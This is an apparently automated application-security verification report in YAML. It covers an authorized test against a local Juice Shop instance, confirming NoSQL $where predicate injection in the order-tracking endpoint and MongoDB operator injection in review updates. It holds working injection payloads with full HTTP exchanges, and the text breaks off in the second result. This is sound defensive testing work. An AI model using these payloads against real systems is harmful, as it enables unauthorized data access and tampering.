@@ -1,0 +1,1325 @@
+meta:
+  schema_version: 1
+  generated: '2026-12-21T16:48:31.726682Z'
+  verifier_version: 0.1.0a1 (b333e48f, 2026-12-21)
+  model: claude-sonnet-5
+  profile: claude
+  model_effort: low
+  model_calls: 22
+  source_assessment: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/results/juice-shop/standard/20261220-120639_dev_125e6e13/appsec-assessment-juice-shop-standard.yaml
+  source_assessment_sha256: d55b9b222ad13b4394a0ba3059572de08492f83cbabf93e169e95efcf4245fc9
+  target:
+    base_url: http://127.0.0.1:32768
+    environment: local
+    reachable: null
+    detected_build: null
+    build_match: unknown
+  scope:
+    file: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/.work/runs/juice-shop/standard/20261221-164803/verification/scope.yaml
+    sha256: d1dd3621c1dc3c1da71a3e55ac0d9727c1b8d007723be576f6b00f18529c9b92
+    owner: appsec-analyzer-test suite
+    window_from: '2026-12-21T16:43:22Z'
+    window_until: '2026-12-22T04:48:22Z'
+  authorization:
+    confirmed: true
+    mode: ci-flag
+    at: '2026-12-21T16:48:24.455979Z'
+  limits:
+    max_requests: 2000
+    max_attempts: 12
+    max_calls: 500
+    max_duration_s: 720.0
+    rate_rps: 5
+    cost_limit_usd: 30.0
+  identities:
+  - role: account-1
+    authenticated: true
+  - role: account-2
+    authenticated: true
+  - role: admin-1
+    authenticated: true
+  summary:
+    confirmed: 2
+    shown_without_exploit: 0
+    not_reproducible: 0
+    blocked: 0
+    inconclusive: 0
+    not_attempted: 0
+    total: 2
+  safety:
+    mode: intrusive
+    read_only: false
+    access_restrictions_assumed: true
+    destructive_actions: forbidden
+    state_changes_cleaned: false
+  contacted_target: true
+  interrupted: false
+  earlier_hints: true
+  model_phases:
+    Test agent:
+      calls: 13
+      seconds: 97.19299999999998
+      usd: 0.3296044
+    Presentation:
+      calls: 3
+      seconds: 34.729
+      usd: 0.1729818
+    Evidence QA:
+      calls: 4
+      seconds: 31.64
+      usd: 0.17482140000000002
+  api_prices: true
+  show_costs: true
+results:
+- result_id: VF-001
+  finding_ref:
+    id: T-034
+    match_key: routes/trackorder.ts|CWE-943
+    instance: routes/trackOrder.ts:18
+    title: NoSQL JavaScript predicate built from order id — routes/trackOrder.ts:18
+    cwe: CWE-943
+    variant: null
+    variant_digest: null
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: behavioural-difference'
+  verdict: confirmed
+  confidence: medium
+  rationale: 'The track-order endpoint concatenates the :id path parameter unsanitized
+    into a MongoDB $where JS predicate. Injecting boolean predicates joined with &&
+    and a closing quote demonstrates real JS evaluation: true predicates (746993===746993,
+    756489!==746993) consistently return the matched order''s data (including the
+    literal ''totalPrice'':8.96 field, response length 351), while false predicates
+    (746993===756489, 756489!==756489) consistently suppress it (response length 98,
+    no order data), across two repeated baseline/true/false cycles. This confirms
+    the id is evaluated as code rather than compared as a literal string, matching
+    CWE-943 predicate injection in routes/trackOrder.ts:18.'
+  proof:
+    checked: true
+    contract: 3
+    steps:
+    - 6
+    - 7
+    - 8
+    - 9
+    - 10
+    - 11
+    - 12
+    - 13
+    - 14
+    - 15
+    kind: boolean
+    form: predicate
+    tested_path: /rest/track-order/:id
+    variant: null
+    hypothesis: The :id parameter is concatenated unsanitized into a MongoDB $where
+      JS predicate string; injecting a boolean predicate via && should preserve the
+      single matching record under a true predicate and suppress it under a false
+      one, proving the id is evaluated as JS code rather than a literal string match.
+    observation_pointer: null
+    observation_text: '"totalPrice":8.96'
+    scope: cited requests only
+  identities_used:
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - Challenge appears enabled at runtime since the quote-breaking payload executed
+    as JS rather than being stripped, consistent with the truncate-only path.
+  - 'Application screenshot unavailable: no application page showing the confirmed
+    effect was captured; for API-only findings the recorded HTTP exchanges are the
+    primary evidence.'
+  - 'Prerequisite read: GET /rest/track-order/1'' || ''1''==''1, a request this finding''s
+    test needed but the assessment does not name (VER-047).'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-034-exchanges.json
+    redacted: true
+    sha256: a499a45c83a87d087539b1cb5b3b88a7982e6a651b9ae074ab12b2d9653d5c09
+  - kind: har
+    path: evidence/T-034-poc.har
+    redacted: true
+    sha256: 63edb20568f53d2430ce8f537242aee041308d7962a7899aade6afd861d9eeb4
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-034-nosql-javascript-predicate-built-from-order-id-http-1.png
+    sha256: 15be65a6146bc66e24c3cb4d04d555f8b693defd2c082c40f0c72e21f1c6167f
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 1
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-034-nosql-javascript-predicate-built-from-order-id-http-2.png
+    sha256: 2edc505b7d37df585bf34419cb05271009a5856d10eaafdf2d6f3ae241332380
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 3
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-034-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/1'%20||%20'1'=='1
+        as anonymous → 200, 920 bytes
+      decisive: false
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b
+        as anonymous → 200, 351 bytes
+      decisive: true
+    - step: 7
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28746993%3D%3D%3D746993%29%20%26%26%20%27x%27%3D%3D%27x
+        as anonymous → 200, 351 bytes
+      decisive: true
+    - step: 8
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28746993%3D%3D%3D756489%29%20%26%26%20%27x%27%3D%3D%27x
+        as anonymous → 200, 98 bytes
+      decisive: true
+    - step: 9
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28756489%21%3D%3D746993%29%20%26%26%20%27x%27%3D%3D%27x
+        as anonymous → 200, 351 bytes
+      decisive: true
+    - step: 10
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28756489%21%3D%3D756489%29%20%26%26%20%27x%27%3D%3D%27x
+        as anonymous → 200, 98 bytes
+      decisive: true
+    - step: 11
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b
+        as anonymous → 200, 351 bytes
+      decisive: true
+    - step: 12
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28746993%3D%3D%3D746993%29%20%26%26%20%27x%27%3D%3D%27x
+        as anonymous → 200, 351 bytes
+      decisive: true
+    - step: 13
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28746993%3D%3D%3D756489%29%20%26%26%20%27x%27%3D%3D%27x
+        as anonymous → 200, 98 bytes
+      decisive: true
+    - step: 14
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28756489%21%3D%3D746993%29%20%26%26%20%27x%27%3D%3D%27x
+        as anonymous → 200, 351 bytes
+      decisive: true
+    - step: 15
+      line: http_request GET http://127.0.0.1:32768/rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28756489%21%3D%3D756489%29%20%26%26%20%27x%27%3D%3D%27x
+        as anonymous → 200, 98 bytes
+      decisive: true
+    shown:
+    - step: 6
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 8
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 351
+
+        etag: W/"15f-H80/mMorBaRkXvMNLVYcJ6eYozM"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:07 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,"bonus":0,"products":[{"quantity":3,"name":"Apple
+        Juice (1000ml)","price":1.99,"total":5.97,"bonus":0},{"quantity":1,"name":"Orange
+        Juice (1000ml)","price":2.99,"total":2.99,"bonus":0}],"eta":"1","delivered":false,"_id":"MuAjRQm5nsTLsvhu6"}]}'
+      role: normal
+      role_label: Baseline request with a known orderId returns the full order record
+      request_excerpt: GET /rest/track-order/5267-e955bea076a2ca5b HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,'
+      facts:
+      - 'Verifier''s observation: text present: ""totalPrice":8.96"'
+    - step: 7
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28746993%3D%3D%3D746993%29%20%26%26%20%27x%27%3D%3D%27x
+        HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 7
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 351
+
+        etag: W/"15f-H80/mMorBaRkXvMNLVYcJ6eYozM"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:08 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,"bonus":0,"products":[{"quantity":3,"name":"Apple
+        Juice (1000ml)","price":1.99,"total":5.97,"bonus":0},{"quantity":1,"name":"Orange
+        Juice (1000ml)","price":2.99,"total":2.99,"bonus":0}],"eta":"1","delivered":false,"_id":"MuAjRQm5nsTLsvhu6"}]}'
+      role: attack
+      role_label: True predicate appended to id still returns the full order record
+      request_excerpt: GET /rest/track-order/⟦5267-e955bea076a2ca5b' && (746993===746993)
+        && 'x'=='x⟧ HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p",⟦"totalPrice":8.96⟧,'
+      facts:
+      - 'Verifier''s observation: text present: ""totalPrice":8.96"'
+      - '⟦5267-e955bea076a2ca5b'' && (746993===746993) && ''x''==''x⟧: true predicate
+        appended to the id parameter'
+      - '⟦"totalPrice":8.96⟧: true predicate still returns the full order record'
+    - step: 8
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28746993%3D%3D%3D756489%29%20%26%26%20%27x%27%3D%3D%27x
+        HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 7
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 98
+
+        etag: W/"62-27mIPis71DvqDAQ1bOO6zEEgeuk"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:08 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b'' && (746993===756489)
+        && ''x''==''x"}]}'
+      role: control
+      role_label: False predicate appended to id suppresses the match (no order found)
+      request_excerpt: GET /rest/track-order/⟦5267-e955bea076a2ca5b' && (746993===756489)
+        && 'x'=='x⟧ HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b'' && (746993===756489)
+        && ''x''==''x"}]}'
+      facts:
+      - 'Verifier''s observation: text absent: ""totalPrice":8.96"'
+      - '⟦5267-e955bea076a2ca5b'' && (746993===756489) && ''x''==''x⟧: false predicate
+        appended to the id parameter'
+    - step: 9
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28756489%21%3D%3D746993%29%20%26%26%20%27x%27%3D%3D%27x
+        HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 6
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 351
+
+        etag: W/"15f-H80/mMorBaRkXvMNLVYcJ6eYozM"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:08 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,"bonus":0,"products":[{"quantity":3,"name":"Apple
+        Juice (1000ml)","price":1.99,"total":5.97,"bonus":0},{"quantity":1,"name":"Orange
+        Juice (1000ml)","price":2.99,"total":2.99,"bonus":0}],"eta":"1","delivered":false,"_id":"MuAjRQm5nsTLsvhu6"}]}'
+      role: attack
+      role_label: Second true predicate pair again returns the full order record
+      request_excerpt: GET /rest/track-order/5267-e955bea076a2ca5b' && (756489!==746993)
+        && 'x'=='x HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,'
+      facts:
+      - 'Verifier''s observation: text present: ""totalPrice":8.96"'
+    - step: 10
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28756489%21%3D%3D756489%29%20%26%26%20%27x%27%3D%3D%27x
+        HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 6
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 98
+
+        etag: W/"62-zCTiIZ37BuObKuXancNIJwMT4jI"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:08 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b'' && (756489!==756489)
+        && ''x''==''x"}]}'
+      role: control
+      role_label: Second false predicate pair again suppresses the match
+      request_excerpt: GET /rest/track-order/5267-e955bea076a2ca5b' && (756489!==756489)
+        && 'x'=='x HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b'' && (756489!==756489)
+        && ''x''==''x"}]}'
+      facts:
+      - 'Verifier''s observation: text absent: ""totalPrice":8.96"'
+    - step: 11
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 6
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 351
+
+        etag: W/"15f-H80/mMorBaRkXvMNLVYcJ6eYozM"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:08 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,"bonus":0,"products":[{"quantity":3,"name":"Apple
+        Juice (1000ml)","price":1.99,"total":5.97,"bonus":0},{"quantity":1,"name":"Orange
+        Juice (1000ml)","price":2.99,"total":2.99,"bonus":0}],"eta":"1","delivered":false,"_id":"MuAjRQm5nsTLsvhu6"}]}'
+      role: normal
+      role_label: Repeat baseline confirms stable match behavior
+      request_excerpt: GET /rest/track-order/5267-e955bea076a2ca5b HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,'
+      facts:
+      - 'Verifier''s observation: text present: ""totalPrice":8.96"'
+    - step: 12
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28746993%3D%3D%3D746993%29%20%26%26%20%27x%27%3D%3D%27x
+        HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 6
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 351
+
+        etag: W/"15f-H80/mMorBaRkXvMNLVYcJ6eYozM"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:09 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,"bonus":0,"products":[{"quantity":3,"name":"Apple
+        Juice (1000ml)","price":1.99,"total":5.97,"bonus":0},{"quantity":1,"name":"Orange
+        Juice (1000ml)","price":2.99,"total":2.99,"bonus":0}],"eta":"1","delivered":false,"_id":"MuAjRQm5nsTLsvhu6"}]}'
+      role: attack
+      role_label: 'Repeat of true control #1 confirms stability'
+      request_excerpt: GET /rest/track-order/5267-e955bea076a2ca5b' && (746993===746993)
+        && 'x'=='x HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,'
+      facts:
+      - 'Verifier''s observation: text present: ""totalPrice":8.96"'
+    - step: 13
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28746993%3D%3D%3D756489%29%20%26%26%20%27x%27%3D%3D%27x
+        HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 6
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 98
+
+        etag: W/"62-27mIPis71DvqDAQ1bOO6zEEgeuk"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:09 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b'' && (746993===756489)
+        && ''x''==''x"}]}'
+      role: control
+      role_label: 'Repeat of false control #1 confirms stability'
+      request_excerpt: GET /rest/track-order/5267-e955bea076a2ca5b' && (746993===756489)
+        && 'x'=='x HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b'' && (746993===756489)
+        && ''x''==''x"}]}'
+      facts:
+      - 'Verifier''s observation: text absent: ""totalPrice":8.96"'
+    - step: 14
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28756489%21%3D%3D746993%29%20%26%26%20%27x%27%3D%3D%27x
+        HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 5
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 351
+
+        etag: W/"15f-H80/mMorBaRkXvMNLVYcJ6eYozM"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:09 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,"bonus":0,"products":[{"quantity":3,"name":"Apple
+        Juice (1000ml)","price":1.99,"total":5.97,"bonus":0},{"quantity":1,"name":"Orange
+        Juice (1000ml)","price":2.99,"total":2.99,"bonus":0}],"eta":"1","delivered":false,"_id":"MuAjRQm5nsTLsvhu6"}]}'
+      role: attack
+      role_label: 'Repeat of true control #2 confirms stability'
+      request_excerpt: GET /rest/track-order/5267-e955bea076a2ca5b' && (756489!==746993)
+        && 'x'=='x HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,'
+      facts:
+      - 'Verifier''s observation: text present: ""totalPrice":8.96"'
+    - step: 15
+      request: 'GET /rest/track-order/5267-e955bea076a2ca5b%27%20%26%26%20%28756489%21%3D%3D756489%29%20%26%26%20%27x%27%3D%3D%27x
+        HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 8
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 98
+
+        etag: W/"62-zCTiIZ37BuObKuXancNIJwMT4jI"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 16:49:09 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b'' && (756489!==756489)
+        && ''x''==''x"}]}'
+      role: control
+      role_label: 'Repeat of false control #2 confirms stability'
+      request_excerpt: GET /rest/track-order/5267-e955bea076a2ca5b' && (756489!==756489)
+        && 'x'=='x HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"orderId":"5267-e955bea076a2ca5b'' && (756489!==756489)
+        && ''x''==''x"}]}'
+      facts:
+      - 'Verifier''s observation: text absent: ""totalPrice":8.96"'
+    presentation:
+      composed_by: test-agent
+      summary: The track-order endpoint builds its MongoDB query as `this.orderId
+        === '<id>'` inside a $where clause using the raw :id path parameter. Appending
+        "' && (true-predicate) && 'x'=='x" to a known orderId still returns that order's
+        full record, while appending a false predicate (e.g. (746993===756489)) returns
+        an empty match (the literal injected string echoed back as a fallback orderId),
+        proving the …
+    why:
+      lead: NoSQL injection through id, because a condition added to id changes what
+        the database query returns.
+      checks:
+      - ok: true
+        name: Why this proves it
+        text: A server that reads the input as a plain value gives a true and a false
+          condition the same answer; here the answer followed whether the condition
+          held. A slower answer alone never counts.
+      - ok: true
+        name: All steps
+        text: 'baseline input, steps 6, 11: text present; true condition, steps 7,
+          9, 12, 14: text present; false condition, steps 8, 10, 13, 15: text absent.
+          The Verifier generated the values at random.'
+      closing: The Verifier checked this in code against the recorded steps; a model's
+        verdict alone never confirms.
+  planning:
+  - step: 5
+    path: /rest/track-order/:id
+    hypothesis: The :id parameter is concatenated unsanitized into a MongoDB $where
+      JS predicate string; injecting a boolean predicate via && should preserve the
+      single matching record under a true predicate and suppress it under a false
+      one, proving the id is evaluated as JS code rather than a literal string match.
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-034-nosql-javascript-predicate-built-from-order-id-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations: []
+    variants:
+    - T-034
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: A confirmed verdict whose proof check passed is not reviewed (VER-046).
+    issues: []
+  selection_reason: null
+  target_location:
+    source_file: routes/trackOrder.ts
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-21T16:48:31.727663Z'
+    finished: '2026-12-21T16:49:57.321301Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-002
+  finding_ref:
+    id: T-062
+    match_key: routes/updateproductreviews.ts|CWE-943
+    instance: routes/updateProductReviews.ts:18
+    title: Review update lacks ownership check — routes/updateProductReviews.ts:18
+    cwe: CWE-943
+    variant: variant-001
+    variant_digest: f8293d146db101ebe3725566cc48dd35c4344c1481e0a3032aeac2889d1572dc
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: behavioural-difference'
+  verdict: confirmed
+  confidence: medium
+  rationale: 'The PATCH /rest/products/reviews route uses req.body.id unsanitized
+    as the MongoDB _id filter. A control-character probe with $regex injected into
+    id produced a backend engine error (HTTP 500) when the regex syntax was unbalanced
+    (steps 8,10), and succeeded (HTTP 200, no engine error) with the balanced counterpart
+    (steps 9,11), confirming the id field is interpreted as a MongoDB query operator
+    rather than a literal id. This confirms the class injection: an object such as
+    {"$ne":-1} or {"$regex":...} is passed directly into the filter with multi:true
+    and no ownership/type check, matching the finding''s described mechanism (routes/updateProductReviews.ts:18).'
+  proof:
+    checked: true
+    contract: 3
+    steps:
+    - 8
+    - 9
+    - 10
+    - 11
+    kind: boolean
+    form: engine-error
+    tested_path: /rest/products/reviews
+    variant: variant-001
+    hypothesis: The id field in PATCH /rest/products/reviews is passed unsanitized
+      into the MongoDB filter; sending unbalanced vs balanced $regex syntax should
+      show a breaking engine error only for the unbalanced form, confirming injection
+      into the filter.
+    observation_pointer: null
+    scope: cited requests only
+  identities_used:
+  - account-1
+  state_changes: []
+  deviation: null
+  observations:
+  - Route has no ownership check comparing authenticated user to review author, matching
+    source at updateProductReviews.ts:18.
+  - 'Application screenshot unavailable: no application page showing the confirmed
+    effect was captured; for API-only findings the recorded HTTP exchanges are the
+    primary evidence.'
+  - 'Prerequisite read: GET /rest/products/1/reviews, a request this finding''s test
+    needed but the assessment does not name (VER-047).'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-062-f8293d146db101eb-exchanges.json
+    redacted: true
+    sha256: 3933ed7fc9416d5e283520dc2dd0e434a5b06d062ef1ecaa8e9e13cb73ce62dc
+  - kind: har
+    path: evidence/T-062-f8293d146db101eb-poc.har
+    redacted: true
+    sha256: f8c0cac23ff5e0b4cd3bcebc42026ac01a625cd2cb27d6b6c177ebdf99800b85
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-062-f8293d146db101eb-review-update-lacks-ownership-check-http-1.png
+    sha256: fdf3b14b2def0c1a4e400e23f31923fdaee330ccbe1122c0fb2f1c3d8bb0cc66
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 3
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-062-f8293d146db101eb-review-update-lacks-ownership-check-http-2.png
+    sha256: 4939f0c1fa720926de1eca8ffddfb2b36bc3490d6fc5c543c6e8920a6cf2a609
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 2
+    composed_by: test-agent
+    reviewable: true
+  - kind: screenshot
+    path: evidence/T-062-f8293d146db101eb-review-update-lacks-ownership-check-explanation-1.png
+    sha256: fd7baeae3c0aa0cc98ad2abf6b2ff0df127c2eb12dadde9a1d533fad44d8ac3b
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    presentation_review: true
+  poc:
